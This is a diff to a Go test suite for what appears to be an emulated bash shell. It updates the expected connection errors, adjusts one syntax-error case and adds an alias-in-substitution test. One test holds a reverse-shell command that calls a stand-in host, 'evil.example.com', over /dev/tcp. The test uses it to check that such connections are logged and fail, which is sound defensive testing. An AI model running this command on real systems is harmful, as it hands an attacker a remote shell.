@@ -83,7 +83,7 @@ func TestSyntaxErrorsAreWordedAsBashWordsThem(t *testing.T) {
 		"{ echo a":                      eof,
 		"echo 'abc":                     "bash: -c: line 1: unexpected EOF while looking for matching `''\n",
 		"echo \"abc":                    "bash: -c: line 1: unexpected EOF while looking for matching `\"'\n",
-		"echo $(ls":                     "bash: -c: line 1: unexpected EOF while looking for matching `)'\n",
+		"echo $(ls":                     "bash: -c: line 2: unexpected EOF while looking for matching `)'\n",
 		"echo a; )":                     near(")", "echo a; )"),
 		"echo a;; echo b":               near(";;", "echo a;; echo b"),
 		"if [[ ! -d /x ]]; then; a; fi": near(";", "if [[ ! -d /x ]]; then; a; fi"),
@@ -245,8 +245,8 @@ func TestCopiesOfRealProgramsStillWork(t *testing.T) {
 func TestDevTCPIsLoggedAndTimesOut(t *testing.T) {
 	h := newHost(t)
 	h.want(`exec 6<>/dev/tcp/203.0.113.5/60140 && echo -n 'GET /' >&6; echo after`,
-		"bash: connect: Connection timed out\nbash: line 1: /dev/tcp/203.0.113.5/60140: Connection timed out\nafter\n", 0)
-	h.want(`bash -i >& /dev/tcp/evil.example.com/4444 0>&1`, "bash: connect: Connection timed out\nbash: line 1: /dev/tcp/evil.example.com/4444: Connection timed out\n", 1)
+		"bash: connect: No route to host\nbash: line 1: /dev/tcp/203.0.113.5/60140: No route to host\nafter\n", 0)
+	h.want(`bash -i >& /dev/tcp/evil.example.com/4444 0>&1`, "bash: connect: No route to host\nbash: line 1: /dev/tcp/evil.example.com/4444: No route to host\n", 1)
 	ev := h.events(event.Forward)
 	if len(ev) != 2 || !strings.Contains(fmt.Sprint(ev[0]), "60140") || !strings.Contains(fmt.Sprint(ev[1]), "evil.example.com") {
 		t.Fatalf("recorded %+v", ev)
@@ -371,4 +371,9 @@ func TestACommandThatPanicsOnlyCrashesItself(t *testing.T) {
 	if len(h.events(event.Internal)) != 1 {
 		t.Error("the panic was not logged")
 	}
+}
+
+// An alias in $( ) is read in the middle of a word.
+func TestAliasInsideASubstitution(t *testing.T) {
+	newHost(t).want("shopt -s expand_aliases\nalias l='echo -n'\nalias e='echo '\nalias x=y\necho 0123456789$(l)a\"$(l b; e x)\"c$(l d)$(e x)", "0123456789abycdy\n", 0)
 }
